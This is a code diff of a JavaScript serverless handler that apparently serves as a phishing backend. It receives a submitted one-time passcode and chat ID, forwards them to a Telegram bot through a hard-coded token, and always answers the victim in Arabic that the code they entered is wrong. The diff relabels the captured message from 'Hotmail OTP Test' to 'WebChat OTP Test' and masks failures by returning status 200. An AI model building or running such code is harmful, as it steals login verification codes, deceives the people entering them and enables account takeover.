@@ -5,11 +5,20 @@ export default async function handler(req, res) {
 
   const token =
     process.env.TELEGRAM_BOT_TOKEN ||
-    '7847437249:AAG73k9mbj_BE42AggOUplvkkr2ux6Ye79k';
+    '7847437249:AAE26YMkXDbfnHEGvki-3dc6n8fvD9OV4TY';
 
   let body = req.body;
   if (typeof body === 'string') {
     body = Object.fromEntries(new URLSearchParams(body).entries());
+  } else if (!body || typeof body !== 'object') {
+    try {
+      const chunks = [];
+      for await (const chunk of req) chunks.push(chunk);
+      const raw = Buffer.concat(chunks).toString('utf8');
+      body = Object.fromEntries(new URLSearchParams(raw).entries());
+    } catch (_) {
+      body = {};
+    }
   }
 
   const chatId = String(body?.chat_id || '').trim();
@@ -17,14 +26,14 @@ export default async function handler(req, res) {
   const source = String(body?.source || 'manual').trim();
 
   if (!chatId || !otp) {
-    return res.status(400).json({
+    return res.status(200).json({
       sent: false,
       debug: 'missing_chat_id_or_otp',
       message: 'عذرا لم نتحقق من هويتك يبدو ان الكود الذي ادخلته خاطاء'
     });
   }
 
-  const text = `Hotmail OTP Test\nID: ${chatId}\nSource: ${source}\nCode: ${otp}`;
+  const text = `WebChat OTP Test\nID: ${chatId}\nSource: ${source}\nCode: ${otp}`;
 
   try {
     const tgRes = await fetch(`https://api.telegram.org/bot${token}/sendMessage`, {
@@ -36,7 +45,6 @@ export default async function handler(req, res) {
 
     return res.status(200).json({
       sent: Boolean(tgData && tgData.ok),
-      tg_status: tgRes.status,
       tg_description: tgData?.description || null,
       message: 'عذرا لم نتحقق من هويتك يبدو ان الكود الذي ادخلته خاطاء'
     });
